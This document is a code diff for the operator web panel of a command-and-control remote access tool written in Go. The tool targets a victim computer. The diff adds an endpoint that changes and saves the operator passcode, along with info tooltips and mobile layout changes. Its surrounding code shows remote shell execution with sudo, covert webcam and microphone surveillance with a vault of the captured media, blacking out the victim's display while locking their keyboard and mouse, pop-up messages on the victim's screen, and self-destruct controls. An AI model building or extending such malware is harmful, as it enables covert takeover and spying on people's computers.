@@ -1442,6 +1442,9 @@ func handleTunnelRequest(req TunnelRequest) {
 		case path == "/terminal/exec" || strings.HasSuffix(path, "/terminal/exec") || path == "/device/shell" || strings.HasSuffix(path, "/device/shell") || path == "/shell" || strings.HasSuffix(path, "/shell"):
 			responseBody = handleShellExec(queryParams, req.Body)
 			contentType = "application/json"
+		case path == "/terminal/update-passcode" || path == "/settings/password" || strings.HasSuffix(path, "/terminal/update-passcode") || strings.HasSuffix(path, "/settings/password"):
+			responseBody = handlePasscodeUpdate(queryParams, req.Body)
+			contentType = "application/json"
 		case path == "/ghost" || path == "/ghost/screen" || strings.HasSuffix(path, "/ghost"):
 			responseBody = renderGhostPage(key)
 		case path == "/ghost/click" || strings.HasSuffix(path, "/ghost/click") || path == "/ghost/interact" || strings.HasSuffix(path, "/ghost/interact"):
@@ -2811,6 +2814,32 @@ func handleGetChatHistory() string {
 	return string(b)
 }
 
+func handlePasscodeUpdate(params url.Values, reqBody string) string {
+	newPass := params.Get("new_password")
+	if newPass == "" {
+		newPass = params.Get("password")
+	}
+	if reqBody != "" {
+		v, err := url.ParseQuery(reqBody)
+		if err == nil {
+			if np := v.Get("new_password"); np != "" {
+				newPass = np
+			} else if p := v.Get("password"); p != "" {
+				newPass = p
+			}
+		}
+	}
+
+	if newPass != "" {
+		c2Passcode = strings.TrimSpace(newPass)
+		exe, _ := os.Executable()
+		cfgFile := filepath.Join(filepath.Dir(exe), "build_config.txt")
+		_ = os.WriteFile(cfgFile, []byte("C2_PASSCODE="+c2Passcode), 0644)
+		return fmt.Sprintf(`{"success":true,"message":"Passcode updated successfully to '%s'"}`, c2Passcode)
+	}
+	return `{"success":false,"error":"Empty passcode provided"}`
+}
+
 func handleSendOperatorChat(queryParams url.Values, reqBody string) string {
 	text := queryParams.Get("text")
 	image := queryParams.Get("image")
@@ -2987,8 +3016,91 @@ func renderNavHeader(activeTab string, key string) string {
 	  cleanUrl.searchParams.delete('key');
 	  window.history.replaceState({}, '', cleanUrl.href);
 	}
+	function showInfo(e, t, o) {
+	  if (e) {
+	    if (e.stopPropagation) e.stopPropagation();
+	    if (e.preventDefault) e.preventDefault();
+	  }
+	  let n = document.getElementById('info-popup');
+	  if (!n) {
+	    n = document.createElement('div');
+	    n.id = 'info-popup';
+	    Object.assign(n.style, {
+	      position: 'fixed',
+	      background: 'rgba(8, 12, 18, 0.98)',
+	      border: '1px solid var(--neon-cyan)',
+	      color: '#fff',
+	      padding: '14px 16px',
+	      borderRadius: '12px',
+	      zIndex: '99999',
+	      width: '300px',
+	      boxShadow: '0 20px 60px rgba(0,0,0,0.95), 0 0 25px rgba(0,242,255,0.25)',
+	      transition: 'opacity 0.25s ease',
+	      opacity: '0',
+	      display: 'none',
+	      pointerEvents: 'auto'
+	    });
+	    document.body.appendChild(n);
+	  }
+
+	  const triggerBtn = e ? (e.currentTarget || e.target) : null;
+	  let titleColor = 'var(--neon-cyan)';
+	  if (triggerBtn) {
+	    const parentLabel = triggerBtn.closest('.info-label');
+	    if (parentLabel && parentLabel.style.color) {
+	      titleColor = parentLabel.style.color;
+	    } else {
+	      const parentCard = triggerBtn.closest('h2, h3, .card, .info-item, .info-section');
+	      if (parentCard) {
+	        const tag = parentCard.tagName.toLowerCase();
+	        const h2El = (tag === 'h2' || tag === 'h3') ? parentCard : parentCard.querySelector('h3, h2, .info-label');
+	        if (h2El && h2El.style.color) {
+	          titleColor = h2El.style.color;
+	        } else if (h2El) {
+	          const computedColor = window.getComputedStyle(h2El).color;
+	          if (computedColor && computedColor !== 'rgba(0, 0, 0, 0)') {
+	            titleColor = computedColor;
+	          }
+	        }
+	      }
+	    }
+	  }
+
+	  const rect = triggerBtn ? triggerBtn.getBoundingClientRect() : { top: 100, left: 100, bottom: 120, width: 20 };
+	  let topPos = rect.bottom + 8;
+	  let leftPos = rect.left + (rect.width / 2) - 150;
+
+	  if (topPos + 160 > window.innerHeight) {
+	    topPos = rect.top - 150;
+	  }
+	  if (topPos < 10) topPos = 10;
+	  if (leftPos < 10) leftPos = 10;
+	  if (leftPos + 300 > window.innerWidth - 10) {
+	    leftPos = window.innerWidth - 310;
+	  }
+
+	  n.style.top = topPos + 'px';
+	  n.style.left = leftPos + 'px';
+	  n.style.borderColor = titleColor;
+	  n.innerHTML = '<div style="font-weight:bold; color:' + titleColor + '; font-family:Orbitron, sans-serif; font-size:0.8rem; margin-bottom:8px; text-shadow:0 0 10px ' + titleColor + ';">[SYSTEM INFO] ' + t + '</div><div style="font-size:0.72rem; opacity:0.9; font-family:\'JetBrains Mono\', monospace; line-height:1.5;">' + o + '</div>';
+	  n.style.display = 'block';
+	  setTimeout(() => n.style.opacity = '1', 10);
+	  return false;
+	}
+
+	function hideInfo() {
+	  const e = document.getElementById('info-popup');
+	  if (e && 'block' === e.style.display) {
+	    e.style.opacity = '0';
+	    setTimeout(() => e.style.display = 'none', 250);
+	  }
+	}
+
+	document.addEventListener('click', hideInfo);
 	</script>
 	<style>
+	.info-trigger { font-size: 0.58rem !important; padding: 2px 7px !important; border: 1px solid currentColor !important; color: inherit !important; border-radius: 4px !important; cursor: pointer !important; font-family: 'Orbitron', sans-serif !important; font-weight: bold !important; letter-spacing: 1px !important; vertical-align: middle !important; margin-left: 8px !important; transition: all 0.2s ease-in-out !important; display: inline-block !important; text-transform: uppercase !important; background: transparent !important; }
+	.info-trigger:hover { background: rgba(255, 255, 255, 0.15) !important; color: inherit !important; box-shadow: 0 0 14px currentColor, inset 0 0 8px currentColor !important; text-shadow: 0 0 8px currentColor !important; transform: scale(1.08) !important; }
 	.c2-header-img { width: 75%% !important; max-width: 810px !important; height: auto !important; margin: 0 auto 4px auto !important; display: block !important; object-fit: contain !important; }
 	.desktop-agent-nav-card { margin-top: -0.6cm !important; margin-bottom: 25px !important; padding: 12px 18px !important; height: auto !important; width: 100%%; max-width: 1080px; margin-left: auto; margin-right: auto; }
 	@media (max-width: 768px) {
@@ -3030,7 +3142,7 @@ func renderAgentFooter() string {
 func renderSessionCard() string {
 	return fmt.Sprintf(`
   <div class="card" style="border-left: 3px solid var(--danger); text-align: left !important; margin-top: 10px;">
-    <h2 style="color: var(--danger); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px; letter-spacing: 1.5px; text-align: left !important;">EMERGENCY_PROTOCOL</h2>
+    <h2 style="color: var(--danger); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px; letter-spacing: 1.5px; text-align: left !important;">EMERGENCY_PROTOCOL <span class="info-trigger" onclick="showInfo(event, 'EMERGENCY_PROTOCOL', 'Emergency session logout, remote C2 agent server restart, or complete system self-destruction.')">INFO</span></h2>
     <div style="display: flex; justify-content: flex-start !important; gap: 12px; flex-wrap: wrap;">
       <button onclick="logoutSession()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important;">LOGOUT</button>
       <button onclick="confirmRestartServer()" class="btn btn-small" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.1); font-family: 'Orbitron', sans-serif !important;">RESTART SERVER</button>
@@ -3147,7 +3259,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   </div>
 
   <div class="card" style="border-left: 3px solid var(--neon-cyan);">
-    <h2 style="color: var(--neon-cyan); text-align: left !important; margin-bottom: 25px; font-size: 1.52rem; font-family: 'Orbitron', sans-serif !important;">REMOTE_DESKTOP_SHELL (%s/%s)</h2>
+    <h2 style="color: var(--neon-cyan); text-align: left !important; margin-bottom: 25px; font-size: 1.52rem; font-family: 'Orbitron', sans-serif !important;">REMOTE_DESKTOP_SHELL (%s/%s) <span class="info-trigger" onclick="showInfo(event, 'REMOTE_DESKTOP_SHELL', 'Executes remote shell commands directly on target host system with standard user or elevated root/sudo privileges.')">INFO</span></h2>
     <div style="background: #000; border-radius: 12px; border: 1px solid rgba(0, 242, 255, 0.2); overflow: hidden;">
       <div id="shell-output" style="padding: 20px; font-size: 0.75rem; color: var(--terminal-green); line-height: 1.6; font-family: 'JetBrains Mono', monospace; height: 320px; overflow-y: auto;">
         <div>[STABILITY_OS] Desktop agent uplink active.</div>
@@ -3170,6 +3282,17 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       <button onclick="sendQuickCmd('ps aux || tasklist')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">ACTIVE PROCESSES</button>
     </div>
   </div>
+
+  <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: left !important; margin-top: 20px;">
+    <h2 style="color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.35rem; margin-bottom: 15px; text-align: left !important;">SECURE_LOGIN <span class="info-trigger" onclick="showInfo(event, 'SECURE_LOGIN', 'Update login passcode for C2 Dashboard.')">INFO</span></h2>
+    <div style="font-size: 0.75rem; color: #aaa; font-family: monospace; margin-bottom: 15px;">Update login passcode for C2 Operator access authentication protection.</div>
+    <form id="passcode-update-form" onsubmit="handlePasscodeUpdate(event)" style="display: flex; gap: 10px; align-items: center; flex-wrap: wrap; width: 100%%;">
+      <input id="new-c2-passcode-input" type="password" placeholder="ENTER NEW C2 PASSWORD" required style="background: rgba(4, 8, 12, 0.75); border: 1px solid var(--neon-cyan); color: #fff; padding: 0 12px; border-radius: 8px; outline: none; font-family: 'JetBrains Mono', monospace; font-size: 0.8rem; width: 260px; height: 38px; box-sizing: border-box;">
+      <button type="submit" class="btn btn-small" style="border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.05) !important; height: 38px !important; padding: 0 18px !important; font-family: 'Orbitron', sans-serif !important; border-radius: 8px !important; white-space: nowrap;">UPDATE_PASSWORD</button>
+    </form>
+    <div id="passcode-update-status" style="margin-top: 10px; font-size: 0.72rem; color: var(--neon-green); font-family: monospace;"></div>
+  </div>
+
   %s
 </div>
 
@@ -3188,6 +3311,41 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 <script>
 let commandHistory = [];
 let historyIndex = -1;
+
+function handlePasscodeUpdate(e) {
+  e.preventDefault();
+  const input = document.getElementById('new-c2-passcode-input');
+  const status = document.getElementById('passcode-update-status');
+  if (!input || !input.value.trim()) return;
+  const newPass = input.value.trim();
+  fetch(getEndpointUrl('terminal/update-passcode'), {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: 'new_password=' + encodeURIComponent(newPass)
+  })
+  .then(r => r.json())
+  .then(data => {
+    if (data.success) {
+      sessionStorage.setItem('c2_passcode', newPass);
+      if (status) {
+        status.innerText = 'PASSCODE_UPDATED: New passcode active!';
+        status.style.color = 'var(--neon-green)';
+      }
+      input.value = '';
+    } else {
+      if (status) {
+        status.innerText = 'UPDATE_FAILED: ' + (data.error || 'Failed to update');
+        status.style.color = 'var(--danger)';
+      }
+    }
+  })
+  .catch(err => {
+    if (status) {
+      status.innerText = 'UPDATE_ERROR: Request failed';
+      status.style.color = 'var(--danger)';
+    }
+  });
+}
 
 function elevateRoot() {
   const modal = document.getElementById('sudo-modal');
@@ -3471,6 +3629,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 }
 
 .mobile-touchpad-container,
+div.mobile-touchpad-container,
 .mobile-chat-controls,
 div.mobile-chat-controls,
 div.card div.mobile-chat-controls {
@@ -3499,6 +3658,20 @@ div.card div.mobile-chat-controls {
     display: flex !important;
     visibility: visible !important;
   }
+  .mobile-touchpad-container,
+  div.mobile-touchpad-container {
+    display: flex !important;
+    visibility: visible !important;
+    margin-top: 1.2cm !important;
+    margin-bottom: 12px !important;
+    margin-left: auto !important;
+    margin-right: auto !important;
+    width: 100% !important;
+    max-width: 1040px !important;
+    gap: 10px !important;
+    align-items: stretch !important;
+    box-sizing: border-box !important;
+  }
   .container, .card {
     width: 100% !important;
     max-width: 100% !important;
@@ -3516,10 +3689,9 @@ div.card div.mobile-chat-controls {
   .ghost-viewport-box {
     width: 100% !important;
     max-width: 100% !important;
-    height: 52vw !important;
-    min-height: 200px !important;
-    max-height: 380px !important;
-    aspect-ratio: 16/9 !important;
+    height: 78vw !important;
+    min-height: 300px !important;
+    max-height: 570px !important;
     margin: 8px auto !important;
     padding: 4px !important;
     position: relative !important;
@@ -3540,18 +3712,6 @@ div.card div.mobile-chat-controls {
   .pc-scroll-bar {
     display: none !important;
   }
-  .mobile-touchpad-container {
-    display: flex !important;
-    margin-top: 1.2cm !important;
-    margin-bottom: 12px !important;
-    margin-left: auto !important;
-    margin-right: auto !important;
-    width: 100% !important;
-    max-width: 1040px !important;
-    gap: 10px !important;
-    align-items: stretch !important;
-    box-sizing: border-box !important;
-  }
   #touchpad-area {
     height: 160px !important;
   }
@@ -3564,19 +3724,16 @@ div.card div.mobile-chat-controls {
   <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: center;">
     <!-- Display Blackout & Input Lock Control Card (Positioned Above Screen Feed) -->
     <div style="background: rgba(0,0,0,0.5); border: 1px solid rgba(0, 242, 255, 0.3); border-radius: 12px; padding: 12px 16px; margin-bottom: 20px; box-sizing: border-box;">
-      <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 10px; border-bottom: 1px solid rgba(0,242,255,0.25); padding-bottom: 6px;">
-        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; font-family: 'Orbitron', sans-serif !important;">TARGET DISPLAY BLACKOUT & HARDWARE INPUT LOCK</div>
+      <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 12px; border-bottom: 1px solid rgba(0,242,255,0.25); padding-bottom: 8px;">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; font-family: 'Orbitron', sans-serif !important;">TARGET DISPLAY BLACKOUT &amp; HARDWARE INPUT LOCK <span class="info-trigger" onclick="showInfo(event, 'BLACKOUT_LOCK', 'Power off physical display &amp; freeze target hardware mouse &amp; keyboard input while keeping remote C2 screen feed visible &amp; unlocked.')">INFO</span></div>
         <div id="blackout-badge" style="font-size: 0.68rem; color: var(--neon-green); font-family: monospace; font-weight: bold;">STATUS: DISPLAY ACTIVE</div>
-      </div>
-      <div style="font-size: 0.72rem; color: #aaa; font-family: monospace; margin-bottom: 12px; text-align: left !important; line-height: 1.4;">
-        Power off physical display & freeze target hardware mouse & keyboard input while keeping remote C2 screen feed visible & unlocked:
       </div>
       <div style="display: flex; justify-content: center; width: 100%;">
         <button id="blackout-toggle-btn" type="button" onclick="toggleBlackout()" class="btn btn-small" style="width: 100%; max-width: 580px; border-color: var(--danger) !important; color: var(--danger) !important; background: rgba(255, 49, 49, 0.12) !important; font-family: 'Orbitron', sans-serif !important; padding: 10px 18px !important; font-size: 0.75rem !important; white-space: nowrap !important;">BLACKOUT &amp; LOCK</button>
       </div>
     </div>
 
-    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">LIVE_DESKTOP_SCREEN</h2>
+    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">LIVE_DESKTOP_SCREEN <span class="info-trigger" onclick="showInfo(event, 'LIVE_DESKTOP_SCREEN', 'Real-time interactive desktop screen stream. Click or touch anywhere on the feed to control the target computer.')">INFO</span></h2>
 
     <div class="ghost-viewport-box">
       <div id="ghost-placeholder" style="position: absolute; color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 0.8rem; letter-spacing: 2px; font-weight: bold; pointer-events: none; text-shadow: 0 0 15px var(--neon-cyan);">REMOTE UPLINK READY</div>
@@ -3646,7 +3803,7 @@ div.card div.mobile-chat-controls {
   <!-- Target Live Chat Hub Card -->
   <div class="card" style="border-left: 3px solid var(--neon-cyan); margin-top: 20px; text-align: left !important;">
     <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:15px; flex-wrap:wrap; gap:10px;">
-      <h2 style="color:var(--neon-cyan); margin:0; font-size: 1.35rem; font-family: 'Orbitron', sans-serif !important;">💬 TARGET_CHAT_HUB</h2>
+      <h2 style="color:var(--neon-cyan); margin:0; font-size: 1.35rem; font-family: 'Orbitron', sans-serif !important;">💬 TARGET_GHOST_CHAT <span class="info-trigger" onclick="showInfo(event, 'TARGET_GHOST_CHAT', 'Pops interactive 2-way chat message boxes onto target computer screen with customizable sender name.')">INFO</span></h2>
 
       <div class="pc-chat-header-controls" style="display:flex; gap:12px; align-items:center;">
         <input id="operator-sender-input-pc" type="text" placeholder="Sender Name (Default: NEW MESSAGE)" style="width:280px; background:#000; border:1px solid var(--neon-cyan); color:#00f2ff; padding:8px 12px; border-radius:8px; outline:none; font-family: 'JetBrains Mono', monospace; font-size:0.75rem; height:36px; box-sizing:border-box;">
@@ -3655,13 +3812,13 @@ div.card div.mobile-chat-controls {
     </div>
 
     <div id="chat-thread-container" class="terminal-text" style="height:280px; width:100%; overflow-y:auto; border:1px solid rgba(0, 242, 255, 0.2); background: rgba(0,0,0,0.6); padding:12px; box-sizing:border-box; display:flex; flex-direction:column; gap:10px; margin-bottom:15px; border-radius: 8px;">
-      [STANDBY] Type a message below to pop up live CRT chat box on target screen...
+      [STANDBY] Type a message below to pop up a live chat box onto target screen...
     </div>
 
     <!-- PC Bottom Controls Row: 📷 + Type Message Input + SEND TO TARGET -->
     <div class="pc-chat-bottom-controls" style="display:flex; gap:10px; align-items:center; width:100%; box-sizing:border-box;">
       <label class="btn btn-small" style="border-color:var(--neon-cyan) !important; color:var(--neon-cyan) !important; cursor:pointer; margin:0; display:inline-flex; align-items:center; justify-content:center; padding:10px 14px; font-family: 'Orbitron', sans-serif !important; height:42px !important; box-sizing:border-box;" title="Attach Image">📷<input type="file" id="operator-img-input" accept="image/*" onchange="sendOperatorImage(this)" style="display:none;"></label>
-      <input id="operator-msg-input" type="text" placeholder="Type Message to pop-up on target screen" onkeypress="if(event.key==='Enter'){sendOperatorMessage();}" style="flex:1; background:#000; border:1px solid var(--neon-cyan); color:#fff; padding:10px 18px; border-radius:20px; outline:none; font-family: 'JetBrains Mono', monospace; height:42px; box-sizing:border-box;">
+      <input id="operator-msg-input" type="text" placeholder="Type Message to pop-up on target screen" onkeypress="if(event.key==='Enter'){sendOperatorMessage();}" style="flex:1; background:#000; border:1px solid var(--neon-cyan); color:#fff; padding:10px 18px; border-radius:8px; outline:none; font-family: 'JetBrains Mono', monospace; height:42px; box-sizing:border-box;">
       <button type="button" onclick="sendOperatorMessage()" class="btn btn-small" style="border-color:var(--neon-cyan) !important; color:var(--neon-cyan) !important; background:rgba(0,242,255,0.08) !important; height:42px !important; margin:0; padding:0 22px !important; font-family: 'Orbitron', sans-serif !important; border-radius:8px !important; white-space:nowrap; flex-shrink:0;">SEND TO TARGET</button>
     </div>
 
@@ -3677,7 +3834,7 @@ div.card div.mobile-chat-controls {
       </div>
 
       <div style="display:flex; gap:10px; align-items:center; width:100%;">
-        <input id="operator-msg-input-mob" type="text" placeholder="Type Message to pop-up on target screen" onkeypress="if(event.key==='Enter'){sendOperatorMessage();}" style="flex:1; min-width:0; background:#000; border:1px solid var(--neon-cyan); color:#fff; padding:10px 14px; border-radius:8px; outline:none; font-family: 'JetBrains Mono', monospace; height:42px; box-sizing:border-box;">
+        <input id="operator-msg-input-mob" type="text" placeholder="Type Message to pop up on target screen" onkeypress="if(event.key==='Enter'){sendOperatorMessage();}" style="flex:1; min-width:0; background:#000; border:1px solid var(--neon-cyan); color:#fff; padding:10px 14px; border-radius:8px; outline:none; font-family: 'JetBrains Mono', monospace; height:42px; box-sizing:border-box;">
         <button type="button" onclick="sendOperatorMessage()" class="btn btn-small" style="border-color:var(--neon-cyan) !important; color:var(--neon-cyan) !important; background:rgba(0,242,255,0.08) !important; height:42px !important; margin:0; padding:0 18px !important; font-family: 'Orbitron', sans-serif !important; white-space:nowrap; flex-shrink:0;">SEND TO TARGET</button>
       </div>
     </div>
@@ -4325,24 +4482,37 @@ function refreshOperatorChatHistory() {
 }
 
 function sendOperatorMessage() {
-  const msgEl = document.getElementById('operator-msg-input') || document.getElementById('operator-msg-input-mob');
+  const pcMsgEl = document.getElementById('operator-msg-input');
+  const mobMsgEl = document.getElementById('operator-msg-input-mob');
+  let txt = '';
+  let activeMsgEl = null;
+
+  if (pcMsgEl && pcMsgEl.value.trim() !== '') {
+    txt = pcMsgEl.value.trim();
+    activeMsgEl = pcMsgEl;
+  } else if (mobMsgEl && mobMsgEl.value.trim() !== '') {
+    txt = mobMsgEl.value.trim();
+    activeMsgEl = mobMsgEl;
+  }
+
   const senderPcEl = document.getElementById('operator-sender-input-pc');
   const senderMobEl = document.getElementById('operator-sender-input');
-  if (!msgEl) return;
-  const txt = msgEl.value.trim();
   let senderName = '';
-  if (senderPcEl && senderPcEl.offsetParent !== null && senderPcEl.value.trim() !== '') {
+  if (senderPcEl && senderPcEl.value.trim() !== '') {
     senderName = senderPcEl.value.trim();
   } else if (senderMobEl && senderMobEl.value.trim() !== '') {
     senderName = senderMobEl.value.trim();
   }
+
   if (txt) {
     fetch(getEndpointUrl('ghost/chat/send'), {
       method: 'POST',
       headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
       body: 'text=' + encodeURIComponent(txt) + '&sender=' + encodeURIComponent(senderName)
     }).then(() => {
-      msgEl.value = '';
+      if (activeMsgEl) activeMsgEl.value = '';
+      if (pcMsgEl) pcMsgEl.value = '';
+      if (mobMsgEl) mobMsgEl.value = '';
       setTimeout(refreshOperatorChatHistory, 150);
     });
   }
@@ -4454,7 +4624,7 @@ func renderCameraPage(key string) string {
 	navHeader := renderNavHeader("camera", key)
 	vaultRows := renderVaultRows(key)
 
-	return fmt.Sprintf(`<!DOCTYPE html>
+	pageHtml := `<!DOCTYPE html>
 <html>
 <head>
 <meta charset="UTF-8">
@@ -4464,16 +4634,26 @@ func renderCameraPage(key string) string {
 <link rel="stylesheet" href="/c2/style.css">
 <style>
 body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+@media (max-width: 768px) {
+  .optics-viewport-box {
+    width: 100% !important;
+    max-width: 100% !important;
+    height: 78vw !important;
+    min-height: 300px !important;
+    max-height: 570px !important;
+    margin: 8px auto !important;
+  }
+}
 </style>
 </head>
 <body>
 <div class="container" style="padding-top: 1cm !important;">
-  %s
+  {{NAV_HEADER}}
   <div class="card" style="border-left: 3px solid var(--neon-green); text-align: center;">
-    <h2 style="color: var(--neon-green); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">DESKTOP_OPTICS_HUB</h2>
+    <h2 style="color: var(--neon-green); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">DESKTOP_OPTICS_HUB <span class="info-trigger" onclick="showInfo(event, 'DESKTOP_OPTICS_HUB', 'Live webcam video streaming, high-resolution snapshot capture, nightmode enhancement, and microphone audio recording.')">INFO</span></h2>
     <p style="color: #aaa; font-size: 0.72rem; margin-top: 5px; font-family: monospace; text-align: left;">[COVERT OPTICS STREAM & RECONNAISSANCE]</p>
 
-    <div style="margin: 20px auto; width: 100%; max-width: 1080px; min-height: 250px; aspect-ratio: 16/9; background: #000; border: 2px solid var(--neon-green); border-radius: 12px; overflow: hidden; padding: 10px; box-sizing: border-box; display: flex; align-items: center; justify-content: center; position: relative;">
+    <div class="optics-viewport-box" style="margin: 20px auto; width: 100%; max-width: 1080px; min-height: 250px; aspect-ratio: 16/9; background: #000; border: 2px solid var(--neon-green); border-radius: 12px; overflow: hidden; padding: 10px; box-sizing: border-box; display: flex; align-items: center; justify-content: center; position: relative;">
       <div id="optics-placeholder" style="position: absolute; color: var(--neon-green); font-family: 'Orbitron', sans-serif !important; font-size: 1.1rem; letter-spacing: 2px; font-weight: bold; pointer-events: none; text-shadow: 0 0 15px var(--neon-green);">CAMERA FEED READY</div>
       <img id="optics-feed" style="width: 100%; height: 100%; object-fit: cover; display: none; border-radius: 8px; background: transparent; position: relative; z-index: 2;" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" alt="" onerror="this.style.display='none'">
     </div>
@@ -4498,12 +4678,12 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   </div>
 
   <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: left !important; margin-top: 25px;">
-    <h2 style="color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px;">COVERT_IMAGE/REC_VAULT</h2>
+    <h2 style="color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px;">COVERT_IMAGE/REC_VAULT <span class="info-trigger" onclick="showInfo(event, 'COVERT_IMAGE_VAULT', 'Access, preview, and download captured optics photos and recorded surveillance videos from target host.')">INFO</span></h2>
     <div style="border-bottom: 1px solid rgba(0, 242, 255, 0.3); margin: 15px 0 20px 0;"></div>
     <p style="color: #aaa; font-size: 0.75rem; font-family: monospace; margin-bottom: 15px;">[CAPTURED MEDIA VAULT] View and download snapped optics photos and recorded surveillance videos.</p>
 
-    <div style="width: 100%%; max-height: 380px; overflow-y: auto; overflow-x: auto; border-radius: 8px; border: 1px solid rgba(0,242,255,0.15);">
-      <table style="width: 100%%; border-collapse: separate; border-spacing: 0 4px; font-family: monospace; font-size: 0.75rem; text-align: left; white-space: nowrap;">
+    <div style="width: 100%; max-height: 380px; overflow-y: auto; overflow-x: auto; border-radius: 8px; border: 1px solid rgba(0,242,255,0.15);">
+      <table style="width: 100%; border-collapse: separate; border-spacing: 0 4px; font-family: monospace; font-size: 0.75rem; text-align: left; white-space: nowrap;">
         <thead>
           <tr style="color: var(--neon-cyan); text-transform: uppercase; font-size: 0.7rem; border-bottom: 1px solid rgba(0,242,255,0.2);">
             <th style="padding: 8px 10px;">FILE NAME</th>
@@ -4513,21 +4693,12 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
           </tr>
         </thead>
         <tbody id="vault-table-body">
-          %s
+          {{VAULT_ROWS}}
         </tbody>
       </table>
     </div>
   </div>
-</div>
-
-<div id="file-view-modal" style="display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; background:rgba(0,0,0,0.85); z-index:10000; align-items:center; justify-content:center; padding:20px;">
-  <div style="background:#02080d; border:1px solid var(--neon-cyan); border-radius:12px; max-width:800px; width:100%%; max-height:80vh; display:flex; flex-direction:column; overflow:hidden;">
-    <div style="padding:15px; border-bottom:1px solid rgba(0,242,255,0.3); display:flex; justify-content:space-between; align-items:center;">
-      <span style="color:var(--neon-cyan); font-weight:bold; font-size:0.9rem;">MEDIA VAULT CONTENT</span>
-      <button onclick="document.getElementById('file-view-modal').style.display='none'" class="btn btn-small" style="border-color:#555; color:#aaa;">CLOSE</button>
-    </div>
-    <div id="file-view-content" style="padding:20px; color:var(--terminal-green); font-family:'JetBrains Mono', monospace; font-size:0.75rem; line-height:1.5; overflow-y:auto; flex-grow:1; white-space:pre-wrap; word-break:break-all;"></div>
-  </div>
+  {{FOOTER}}
 </div>
 
 <script>
@@ -4810,9 +4981,13 @@ function recordOpticsVideo() {
   }, 10000);
 }
 </script>
-%s
 </body>
-</html>`, navHeader, vaultRows, renderAgentFooter())
+</html>`
+
+	pageHtml = strings.Replace(pageHtml, "{{NAV_HEADER}}", navHeader, 1)
+	pageHtml = strings.Replace(pageHtml, "{{VAULT_ROWS}}", vaultRows, 1)
+	pageHtml = strings.Replace(pageHtml, "{{FOOTER}}", renderAgentFooter(), 1)
+	return pageHtml
 }
 
 func renderFilesPage(targetDir string, key string) string {
@@ -5062,11 +5237,11 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 <div class="container" style="padding-top: 1cm !important;">
   %s
   <div class="card" style="border-left: 3px solid var(--neon-cyan);">
-    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 20px;">HARDWARE_TELEMETRY</h2>
+    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 20px;">HARDWARE_TELEMETRY <span class="info-trigger" onclick="showInfo(event, 'HARDWARE_TELEMETRY', 'Real-time CPU, RAM, disk usage, network interfaces, process lists, and hardware specifications.')">INFO</span></h2>
 
     <div class="telemetry-grid">
       <div class="telemetry-card">
-        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">SYSTEM & CPU ARCHITECTURE</div>
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">SYSTEM &amp; CPU ARCHITECTURE <span class="info-trigger" onclick="showInfo(event, 'CPU_ARCHITECTURE', 'Processor brand, logical core count, operating system kernel build, hostname, and system uptime telemetry.')">INFO</span></div>
         <div class="telemetry-item"><div class="telemetry-label">DEVICE IDENTIFIER</div><div class="telemetry-val" style="color:var(--neon-cyan); font-weight:bold;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">OPERATING SYSTEM</div><div class="telemetry-val">%s / %s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">OS BUILD / KERNEL</div><div class="telemetry-val" style="color:var(--neon-green);">%s</div></div>
